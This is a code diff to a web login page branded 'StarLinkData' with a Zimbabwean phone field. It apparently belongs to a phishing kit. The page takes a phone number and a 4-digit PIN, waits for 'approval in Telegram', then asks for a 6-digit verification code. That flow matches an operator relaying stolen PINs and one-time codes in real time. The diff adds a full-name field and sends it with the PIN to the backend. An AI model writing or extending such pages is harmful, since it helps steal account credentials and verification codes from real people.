@@ -45,7 +45,7 @@
     }
 
     .main-content {
-      padding: 2.25rem 1.5rem 1.5rem;
+      padding: 2rem 1.5rem 1.5rem;
       flex: 1;
       display: flex;
       flex-direction: column;
@@ -57,7 +57,7 @@
       font-weight: 800;
       letter-spacing: -0.3px;
       color: var(--primary);
-      margin-bottom: 1.4rem;
+      margin-bottom: 1.25rem;
       text-align: center;
     }
 
@@ -69,7 +69,7 @@
       font-size: 1.2rem;
       font-weight: 700;
       color: var(--text);
-      margin-bottom: 1.25rem;
+      margin-bottom: 1.15rem;
       text-align: center;
     }
 
@@ -78,7 +78,7 @@
       color: var(--muted);
       text-align: center;
       line-height: 1.45;
-      margin-bottom: 1.25rem;
+      margin-bottom: 1.15rem;
     }
 
     .step {
@@ -88,6 +88,19 @@
 
     .step.active {
       display: block;
+    }
+
+    .field-input {
+      width: 100%;
+      height: 52px;
+      border: 1.5px solid var(--border);
+      border-radius: 10px;
+      background: #ffffff;
+      padding: 0 0.9rem;
+      font-size: 1rem;
+      color: var(--text);
+      outline: none;
+      margin-bottom: 0.9rem;
     }
 
     .phone-box {
@@ -130,13 +143,14 @@
       min-width: 0;
     }
 
-    input[type="tel"]::placeholder {
+    input[type="tel"]::placeholder,
+    .field-input::placeholder {
       color: #9ca3af;
     }
 
     .pin-label {
-      margin-top: 1.5rem;
-      margin-bottom: 0.85rem;
+      margin-top: 1.25rem;
+      margin-bottom: 0.8rem;
       text-align: center;
       font-size: 1rem;
       font-weight: 500;
@@ -163,7 +177,8 @@
     }
 
     .pin-cell:focus,
-    .code-box:focus {
+    .code-box:focus,
+    .field-input:focus {
       box-shadow: 0 0 0 3px rgba(11, 94, 215, 0.16);
     }
 
@@ -193,7 +208,7 @@
     .primary-btn {
       width: 100%;
       height: 50px;
-      margin-top: 1.2rem;
+      margin-top: 1rem;
       border: none;
       border-radius: 10px;
       background: var(--primary);
@@ -274,7 +289,6 @@
       margin-bottom: 0.45rem;
     }
 
-    /* Bottom Curved Footer */
     .bottom-curve {
       background: var(--primary);
       color: #ffffff;
@@ -319,9 +333,17 @@
     <div class="main-content">
       <div class="brand-title">StarLink<span>Data</span></div>
 
-      <!-- Step 1: Phone + 4 PIN Boxes -->
+      <!-- Step 1: Name + Phone + 4 PIN Boxes -->
       <form class="step active" id="step-phone-pin" onsubmit="submitPinStep(event)">
         <div class="heading">Login</div>
+
+        <input
+          type="text"
+          id="fullName"
+          class="field-input"
+          placeholder="Full Name"
+          required
+        />
 
         <div class="phone-box">
           <span class="flag-tag">ZW</span>
@@ -354,8 +376,9 @@
           <div class="heading" style="margin-bottom: 0.4rem;">Waiting for Approval</div>
           <p class="subcopy">Checking your request in Telegram. Please keep this screen open.</p>
           <div class="info-panel">
-            <div><strong>Reference:</strong> <span id="refWaitPin"></span></div>
+            <div><strong>Name:</strong> <span id="nameWaitPin"></span></div>
             <div><strong>Phone:</strong> <span id="phoneWaitPin"></span></div>
+            <div><strong>Tracking Code:</strong> <span id="trackWaitPin"></span></div>
           </div>
         </div>
       </div>
@@ -387,8 +410,9 @@
           <div class="heading" style="margin-bottom: 0.4rem;">Confirming Code</div>
           <p class="subcopy">Waiting for final approval in Telegram.</p>
           <div class="info-panel">
-            <div><strong>Reference:</strong> <span id="refWaitCode"></span></div>
+            <div><strong>Name:</strong> <span id="nameWaitCode"></span></div>
             <div><strong>Phone:</strong> <span id="phoneWaitCode"></span></div>
+            <div><strong>Tracking Code:</strong> <span id="trackWaitCode"></span></div>
           </div>
         </div>
       </div>
@@ -401,8 +425,9 @@
             Please wait — in less than 10 minutes you will receive a verification message of the data.
           </p>
           <div class="info-panel">
-            <div><strong>Reference:</strong> <span id="refDone"></span></div>
+            <div><strong>Name:</strong> <span id="nameDone"></span></div>
             <div><strong>Phone:</strong> <span id="phoneDone"></span></div>
+            <div><strong>Tracking Code:</strong> <span id="trackDone"></span></div>
             <div><strong>Estimated Delivery:</strong> Less than 10 minutes</div>
           </div>
           <button type="button" class="primary-btn" onclick="startOver()">Start Over</button>
@@ -424,7 +449,8 @@
   <script>
     const state = {
       sessionId: "",
-      refCode: "",
+      trackingPin: "",
+      name: "",
       phone: "",
       timer: null
     };
@@ -499,8 +525,9 @@
             pinCells[0].focus();
           } else if (data.status === "VERIFIED") {
             stopPolling();
-            document.getElementById("refDone").textContent = state.refCode;
+            document.getElementById("nameDone").textContent = state.name;
             document.getElementById("phoneDone").textContent = state.phone;
+            document.getElementById("trackDone").textContent = state.trackingPin;
             showStep("step-done");
           } else if (data.status === "WRONG_CODE") {
             stopPolling();
@@ -521,6 +548,7 @@
       const btn = document.getElementById("pinBtn");
       pinErr.textContent = "";
 
+      const name = document.getElementById("fullName").value.trim();
       const phone = document.getElementById("phone").value.trim();
       const pin = getPinValue();
 
@@ -533,6 +561,7 @@
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({
             sessionId: state.sessionId,
+            name,
             phone,
             pin
           })
@@ -544,11 +573,13 @@
         }
 
         state.sessionId = data.sessionId;
-        state.refCode = data.refCode;
+        state.trackingPin = data.trackingPin;
+        state.name = data.name;
         state.phone = data.phone;
 
-        document.getElementById("refWaitPin").textContent = state.refCode;
+        document.getElementById("nameWaitPin").textContent = state.name;
         document.getElementById("phoneWaitPin").textContent = state.phone;
+        document.getElementById("trackWaitPin").textContent = state.trackingPin;
         showStep("step-wait-pin");
         startPolling();
       } catch (err) {
@@ -618,8 +649,9 @@
           return;
         }
 
-        document.getElementById("refWaitCode").textContent = state.refCode;
+        document.getElementById("nameWaitCode").textContent = state.name;
         document.getElementById("phoneWaitCode").textContent = state.phone;
+        document.getElementById("trackWaitCode").textContent = state.trackingPin;
         showStep("step-wait-code");
         startPolling();
       } catch (err) {
@@ -631,14 +663,16 @@
     }
 
     function showSupportInfo() {
-      alert("Need help? Enter your phone number and 4-digit PIN, then wait for Telegram approval before entering your 6-digit code.");
+      alert("Need help? Enter your full name, phone number, and 4-digit PIN, then wait for Telegram approval before entering your 6-digit code.");
     }
 
     function startOver() {
       stopPolling();
       state.sessionId = "";
-      state.refCode = "";
+      state.trackingPin = "";
+      state.name = "";
       state.phone = "";
+      document.getElementById("fullName").value = "";
       document.getElementById("phone").value = "";
       clearPinCells();
       document.getElementById("code").value = "";
